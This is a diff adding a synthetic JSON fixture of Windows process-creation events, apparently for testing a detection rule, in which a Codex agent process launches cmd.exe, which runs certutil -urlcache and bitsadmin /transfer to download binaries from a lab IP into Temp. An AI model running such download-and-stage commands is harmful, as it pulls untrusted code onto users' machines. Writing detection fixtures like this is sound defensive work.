@@ -1,0 +1,47 @@
+{
+  "description": "Codex opens cmd.exe; cmd.exe starts certutil -urlcache and bitsadmin /transfer against a lab host.",
+  "provenance": "synthetic: hand-written in the shape of real SecurityEvent events",
+  "tables": {
+    "SecurityEvent": [
+      {
+        "TimeGenerated": "2026-11-24T11:00:00.100Z",
+        "Computer": "LAB-WIN11",
+        "EventID": 4688,
+        "Account": "LAB\\labuser",
+        "SubjectUserName": "labuser",
+        "SubjectDomainName": "LAB",
+        "NewProcessName": "C:\\Windows\\System32\\cmd.exe",
+        "NewProcessId": "0x3d20",
+        "ParentProcessName": "C:\\Users\\labuser\\AppData\\Local\\Programs\\codex\\codex.exe",
+        "ProcessId": "0x41c0",
+        "CommandLine": "cmd.exe /d /s /c \"scripts\\fetch.cmd\""
+      },
+      {
+        "TimeGenerated": "2026-11-24T11:00:00.600Z",
+        "Computer": "LAB-WIN11",
+        "EventID": 4688,
+        "Account": "LAB\\labuser",
+        "SubjectUserName": "labuser",
+        "SubjectDomainName": "LAB",
+        "NewProcessName": "C:\\Windows\\System32\\certutil.exe",
+        "NewProcessId": "0x3d58",
+        "ParentProcessName": "C:\\Windows\\System32\\cmd.exe",
+        "ProcessId": "0x3d20",
+        "CommandLine": "certutil.exe -urlcache -split -f http://198.51.100.20/tool.bin C:\\Users\\labuser\\AppData\\Local\\Temp\\tool.bin"
+      },
+      {
+        "TimeGenerated": "2026-11-24T11:00:01.300Z",
+        "Computer": "LAB-WIN11",
+        "EventID": 4688,
+        "Account": "LAB\\labuser",
+        "SubjectUserName": "labuser",
+        "SubjectDomainName": "LAB",
+        "NewProcessName": "C:\\Windows\\System32\\bitsadmin.exe",
+        "NewProcessId": "0x3d80",
+        "ParentProcessName": "C:\\Windows\\System32\\cmd.exe",
+        "ProcessId": "0x3d20",
+        "CommandLine": "bitsadmin.exe /transfer job1 /download /priority normal http://198.51.100.20/tool2.bin C:\\Users\\labuser\\AppData\\Local\\Temp\\tool2.bin"
+      }
+    ]
+  }
+}
